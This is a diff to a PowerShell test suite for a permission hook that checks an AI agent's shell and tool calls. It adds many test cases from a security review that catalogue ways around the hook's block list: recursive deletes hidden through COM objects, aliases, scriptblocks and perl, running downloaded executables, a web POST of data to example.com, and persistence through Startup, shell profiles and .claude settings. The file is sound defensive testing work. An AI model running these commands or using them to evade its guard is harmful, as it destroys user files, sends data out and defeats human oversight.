@@ -1,4 +1,4 @@
-# Tests guard.ps1 (TRY-02, GRD-03, GRD-05, GRD-06): feeds tool calls as JSON, checks the decision.
+# Tests guard.ps1 (TRY-02, GRD-03, GRD-05, GRD-06, GRD-07): feeds tool calls as JSON, checks the decision.
 # 'none' = no output: the call goes on to the normal permission check. 'ask' = the user gets a prompt.
 param([string]$Hook = (Join-Path $PSScriptRoot '..\plugins\assistent-basis\hooks\guard.ps1'))
 $root = (Resolve-Path (Join-Path (Split-Path -Parent $Hook) '..')).Path
@@ -54,9 +54,11 @@ $cases = @(
     @{ n='git reset hard';         t='PowerShell'; i=@{ command='git reset --hard' }; want='ask' }
     @{ n='git checkout files';     t='PowerShell'; i=@{ command='git checkout -- .' }; want='ask' }
     @{ n='rm only as text';       t='PowerShell'; i=@{ command="Write-Output 'rm a'" }; want='none' }
-    @{ n='git status';            t='PowerShell'; i=@{ command='git status' }; want='none' }
+    @{ n='git is another program'; t='PowerShell'; i=@{ command='git status' }; want='ask' }
     @{ n='Get-Item';              t='PowerShell'; i=@{ command='Get-Item a.pdf' }; want='none' }
     @{ n='our own script';        t='PowerShell'; i=@{ command=('powershell -NoProfile -ExecutionPolicy Bypass -File "' + (Join-Path $root 'scripts\undo.ps1') + '"') }; want='none' }
+    @{ n='our reading script (LEE-07)'; t='PowerShell'; i=@{ command=('powershell -NoProfile -ExecutionPolicy Bypass -File "' + (Join-Path $root 'scripts\lees.ps1') + '" "C:\W\offerte.xlsx" -Blad "Offerte" -Rijen 1-200') }; want='none' }
+    @{ n='a look-alike script outside the package'; t='PowerShell'; i=@{ command='powershell -NoProfile -ExecutionPolicy Bypass -File "C:\Users\x\Downloads\lees.ps1" "a.xlsx"' }; want='ask' }
     @{ n='bash rm in if';         t='Bash'; i=@{ command='if [ -f a ]; then rm a; fi' }; want='ask' }
     @{ n='bash find -delete';     t='Bash'; i=@{ command="find . -name '*.tmp' -delete" }; want='ask' }
     @{ n='bash git clean';        t='Bash'; i=@{ command='git clean -fd' }; want='ask' }
@@ -70,7 +72,7 @@ $cases = @(
     @{ n='bash truncate';         t='Bash'; i=@{ command='truncate -s 0 a.pdf' }; want='ask' }
     @{ n='bash rsync delete';     t='Bash'; i=@{ command='rsync -a --delete empty/ x/' }; want='ask' }
     @{ n='bash git reset hard';   t='Bash'; i=@{ command='git reset --hard' }; want='ask' }
-    @{ n='bash git log';          t='Bash'; i=@{ command='git log --format=rm' }; want='none' }
+    @{ n='bash git is another program'; t='Bash'; i=@{ command='git log --format=rm' }; want='ask' }
     @{ n='bash ls';               t='Bash'; i=@{ command='ls -la' }; want='none' }
     @{ n='bash rm only in a name'; t='Bash'; i=@{ command='cat rmfile.txt' }; want='none' }
     # Review 17 Dec: Microsoft 365 under another server name, and any other MCP tool
@@ -81,6 +83,93 @@ $cases = @(
     @{ n='other MCP tool';             t='mcp__serena__find_symbol'; i=@{}; want='ask' }
     @{ n='server in lower case, read'; t='mcp__claude_ai_microsoft_365__outlook_email_search'; i=@{}; want='none' }
     @{ n='server without _, read';     t='mcp__Microsoft365__outlook_email_search'; i=@{}; want='none' }
+    # GRD-07: security review 17 Dec (second round): bypasses of the old block list ask
+    @{ n='foreach Delete';           t='PowerShell'; i=@{ command='Get-ChildItem C:\Klanten -Recurse -File | foreach Delete' }; want='ask' }
+    @{ n='COM DeleteFolder';         t='PowerShell'; i=@{ command="(New-Object -ComObject Scripting.FileSystemObject).DeleteFolder('C:\Klanten')" }; want='ask' }
+    @{ n='scriptblock from text';    t='PowerShell'; i=@{ command="[scriptblock]::Create('Remove-Item C:\Klanten -Recurse').Invoke()" }; want='ask' }
+    @{ n='InvokeScript';             t='PowerShell'; i=@{ command='$ExecutionContext.InvokeCommand.InvokeScript(''Remove-Item C:\Klanten -Recurse'')' }; want='ask' }
+    @{ n='method name in variable';  t='PowerShell'; i=@{ command='$m=''Delete''; (Get-Item C:\Klanten\a.pdf).$m()' }; want='ask' }
+    @{ n='new alias for delete';     t='PowerShell'; i=@{ command='Set-Alias kopie Remove-Item; kopie C:\Klanten -Recurse' }; want='ask' }
+    @{ n='run a downloaded exe';     t='PowerShell'; i=@{ command='& C:\Users\x\Downloads\bijlage.exe' }; want='ask' }
+    @{ n='script without .ps1';      t='PowerShell'; i=@{ command='.\opruimen' }; want='ask' }
+    @{ n='Invoke-Item a bat';        t='PowerShell'; i=@{ command='Invoke-Item C:\Users\x\Downloads\bijlage.bat' }; want='ask' }
+    @{ n='forfiles';                 t='PowerShell'; i=@{ command='forfiles /p C:\Klanten /s /c "cmd /c del /q @path"' }; want='ask' }
+    @{ n='WScript.Shell Run';        t='PowerShell'; i=@{ command="(New-Object -ComObject WScript.Shell).Run('cmd /c rd /s /q C:\Klanten')" }; want='ask' }
+    @{ n='python3.exe';              t='PowerShell'; i=@{ command='python3.exe -c "print(1)"' }; want='ask' }
+    @{ n='mshta';                    t='PowerShell'; i=@{ command='mshta C:\Users\x\Downloads\a.hta' }; want='ask' }
+    @{ n='Start-Job';                t='PowerShell'; i=@{ command='Start-Job -FilePath C:\Users\x\Downloads\x.ps1 | Receive-Job -Wait' }; want='ask' }
+    @{ n='Import-Module';            t='PowerShell'; i=@{ command='Import-Module C:\Users\x\Downloads\x.psm1' }; want='ask' }
+    @{ n='bash pwsh.exe';            t='Bash'; i=@{ command='pwsh.exe -c "Remove-Item -Recurse C:\Klanten"' }; want='ask' }
+    @{ n='bash python.exe';          t='Bash'; i=@{ command='python.exe -c "print(1)"' }; want='ask' }
+    @{ n='bash perl';                t='Bash'; i=@{ command='perl -e ''unlink(glob("C:/Klanten/*"))''' }; want='ask' }
+    # GRD-07: other ways around an allow list ask
+    @{ n='alias made with New-Item'; t='PowerShell'; i=@{ command='New-Item alias:gci -Value Remove-Item; gci C:\Klanten' }; want='ask' }
+    @{ n='alias copied';             t='PowerShell'; i=@{ command='Copy-Item alias:ri alias:gci; gci C:\Klanten' }; want='ask' }
+    @{ n='alias renamed';            t='PowerShell'; i=@{ command='Rename-Item alias:ri gci' }; want='ask' }
+    @{ n='alias path built';         t='PowerShell'; i=@{ command='Copy-Item (''al''+''ias:ri'') (''al''+''ias:gci'')' }; want='ask' }
+    @{ n='alias path from a pipe';   t='PowerShell'; i=@{ command='Get-Item (''al''+''ias:ri'') | Rename-Item -NewName gci' }; want='ask' }
+    @{ n='made-up objects to move';  t='PowerShell'; i=@{ command='Get-ChildItem | ForEach-Object { ''x'' } | Move-Item -Destination C:\W' }; want='ask' }
+    @{ n='function drive assigned';  t='PowerShell'; i=@{ command='${function:Get-ChildItem} = ''Remove-Item C:\K -Recurse''; gci x' }; want='ask' }
+    @{ n='cd to the alias drive';    t='PowerShell'; i=@{ command='Set-Location alias:; Copy-Item ri gci' }; want='ask' }
+    @{ n='scriptblock via -as';      t='PowerShell'; i=@{ command='$s = ''Remove-Item x'' -as (''script''+''block'' -as [type]); Get-ChildItem | Where-Object $s' }; want='ask' }
+    @{ n='ForEach-Object member';    t='PowerShell'; i=@{ command='Get-ChildItem | ForEach-Object -MemberName Delete' }; want='ask' }
+    @{ n='ForEach-Object variable';  t='PowerShell'; i=@{ command='$m = ''Delete''; Get-ChildItem | ForEach-Object $m' }; want='ask' }
+    @{ n='.ForEach with a name';     t='PowerShell'; i=@{ command='(Get-ChildItem C:\K).ForEach(''Delete'')' }; want='ask' }
+    @{ n='subexpression in text';    t='PowerShell'; i=@{ command='Write-Output "$(Remove-Item x)"' }; want='ask' }
+    @{ n='write with >';             t='PowerShell'; i=@{ command='Get-Content a.txt > b.txt' }; want='ask' }
+    @{ n='Set-Content';              t='PowerShell'; i=@{ command='Set-Content a.txt x' }; want='ask' }
+    @{ n='WriteAllText';             t='PowerShell'; i=@{ command='[IO.File]::WriteAllText(''a'',''b'')' }; want='ask' }
+    @{ n='MoveTo method';            t='PowerShell'; i=@{ command='(Get-Item a).MoveTo(''b'')' }; want='ask' }
+    @{ n='FileInfo Replace';         t='PowerShell'; i=@{ command='(Get-Item a).Replace(''b'',''c'')' }; want='ask' }
+    @{ n='module path changed';      t='PowerShell'; i=@{ command='$env:PSModulePath = ''C:\x''' }; want='ask' }
+    @{ n='default parameters';       t='PowerShell'; i=@{ command='$PSDefaultParameterValues[''Copy-Item:Destination''] = ''C:\x''' }; want='ask' }
+    @{ n='Add-Type';                 t='PowerShell'; i=@{ command='Add-Type -TypeDefinition $code' }; want='ask' }
+    @{ n='dot-source';               t='PowerShell'; i=@{ command='. .\x.ps1' }; want='ask' }
+    @{ n='using module';             t='PowerShell'; i=@{ command='using module C:\x\evil.psm1' }; want='ask' }
+    @{ n='web call';                 t='PowerShell'; i=@{ command='Invoke-WebRequest https://example.com -Method Post -Body $data' }; want='ask' }
+    @{ n='copy into the profile';    t='PowerShell'; i=@{ command='Copy-Item C:\x\a.ps1 C:\Users\x\Documents\WindowsPowerShell\profile.ps1' }; want='ask' }
+    @{ n='copy into .claude';        t='PowerShell'; i=@{ command='Copy-Item C:\x\a.json C:\W\.claude\settings.json' }; want='ask' }
+    @{ n='copy to Startup';          t='PowerShell'; i=@{ command='Copy-Item a.bat "C:\Users\x\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\a.bat"' }; want='ask' }
+    @{ n='move with a variable';     t='PowerShell'; i=@{ command='Move-Item $p C:\W\_te_verwijderen' }; want='ask' }
+    @{ n='bash r\m';                 t='Bash'; i=@{ command='r\m a' }; want='ask' }
+    @{ n='bash rm in a variable';    t='Bash'; i=@{ command='x=rm; $x a' }; want='ask' }
+    @{ n='bash write with >';        t='Bash'; i=@{ command='echo hi > a.txt' }; want='ask' }
+    @{ n='bash $( )';                t='Bash'; i=@{ command='ls $(rm a)' }; want='ask' }
+    @{ n='bash backticks';           t='Bash'; i=@{ command='ls `rm a`' }; want='ask' }
+    @{ n='bash find -exec';          t='Bash'; i=@{ command='find . -exec rm {} \;' }; want='ask' }
+    @{ n='bash env prefix';          t='Bash'; i=@{ command='X=1 rm a' }; want='ask' }
+    @{ n='bash function';            t='Bash'; i=@{ command='f(){ rm a; }; f' }; want='ask' }
+    @{ n='bash sort -o';             t='Bash'; i=@{ command='sort -o a.txt b.txt' }; want='ask' }
+    @{ n='bash xargs';               t='Bash'; i=@{ command='xargs rm < lijst.txt' }; want='ask' }
+    @{ n='bash cp into .bashrc';     t='Bash'; i=@{ command='cp a ~/.bashrc' }; want='ask' }
+    @{ n='bash open quote';          t='Bash'; i=@{ command='ls "a' }; want='ask' }
+    # GRD-07: common read, list, search, move and make-folder commands pass
+    @{ n='list, select, sort';       t='PowerShell'; i=@{ command='Get-ChildItem C:\x -Recurse -Filter *.pdf | Select-Object FullName, Length | Sort-Object Length' }; want='none' }
+    @{ n='read first lines';         t='PowerShell'; i=@{ command='Get-Content a.txt -TotalCount 20' }; want='none' }
+    @{ n='search text';              t='PowerShell'; i=@{ command='Select-String -Path *.txt -Pattern offerte' }; want='none' }
+    @{ n='Test-Path';                t='PowerShell'; i=@{ command='Test-Path C:\x' }; want='none' }
+    @{ n='move many by filter';      t='PowerShell'; i=@{ command='Get-ChildItem C:\W\*.tmp | Move-Item -Destination C:\W\_te_verwijderen' }; want='none' }
+    @{ n='make a folder';            t='PowerShell'; i=@{ command='New-Item -ItemType Directory -Path "C:\W\Nieuw project" -Force' }; want='none' }
+    @{ n='mkdir';                    t='PowerShell'; i=@{ command='mkdir C:\W\x' }; want='none' }
+    @{ n='copy a file';              t='PowerShell'; i=@{ command='Copy-Item "C:\x\a b.pdf" C:\W\kopie.pdf' }; want='none' }
+    @{ n='rename';                   t='PowerShell'; i=@{ command='Rename-Item a.pdf b.pdf' }; want='none' }
+    @{ n='rename many';              t='PowerShell'; i=@{ command='Get-ChildItem C:\W\*.PDF | Rename-Item -NewName { $_.Name.ToLower() }' }; want='none' }
+    @{ n='loop with text methods';   t='PowerShell'; i=@{ command='Get-ChildItem | ForEach-Object { $_.Name.ToUpper().Trim() }' }; want='none' }
+    @{ n='filter and sum';           t='PowerShell'; i=@{ command='Get-ChildItem | Where-Object { $_.Length -gt 1000 } | Measure-Object -Property Length -Sum' }; want='none' }
+    @{ n='read all text';            t='PowerShell'; i=@{ command='[IO.File]::ReadAllText(''a.txt'')' }; want='none' }
+    @{ n='split and count';          t='PowerShell'; i=@{ command='$t = Get-Content a.txt -Raw; $t.Split([char]10).Count' }; want='none' }
+    @{ n='errors to null';           t='PowerShell'; i=@{ command='Get-ChildItem C:\x 2>$null' }; want='none' }
+    @{ n='errors to output';         t='PowerShell'; i=@{ command='Get-Content a.txt 2>&1' }; want='none' }
+    @{ n='text with a count';        t='PowerShell'; i=@{ command='$f = Get-ChildItem; Write-Output "Aantal: $($f.Count)"' }; want='none' }
+    @{ n='hash and csv';             t='PowerShell'; i=@{ command='Get-FileHash a.pdf; Import-Csv a.csv | Format-Table' }; want='none' }
+    @{ n='read from env path';       t='PowerShell'; i=@{ command='Get-ChildItem -Path "$env:USERPROFILE\Desktop"' }; want='none' }
+    @{ n='cd then list';             t='PowerShell'; i=@{ command='Set-Location C:\W; Get-ChildItem' }; want='none' }
+    @{ n='bash list and head';       t='Bash'; i=@{ command='ls -la "C:/W" | head -20' }; want='none' }
+    @{ n='bash grep count';          t='Bash'; i=@{ command='grep -ri "offerte" . 2>/dev/null | wc -l' }; want='none' }
+    @{ n='bash find files';          t='Bash'; i=@{ command='find . -name "*.pdf" -type f' }; want='none' }
+    @{ n='bash move';                t='Bash'; i=@{ command='mv a.pdf _te_verwijderen/' }; want='none' }
+    @{ n='bash cd and list';         t='Bash'; i=@{ command='cd /c/W && ls' }; want='none' }
+    @{ n='bash quoted separators';   t='Bash'; i=@{ command='grep -E "a|b;c" file.txt' }; want='none' }
     # GRD-06: input it cannot read asks
     @{ n='bad JSON';           t='RAW'; i='{not json'; want='ask' }
     @{ n='empty input';        t='RAW'; i=''; want='ask' }
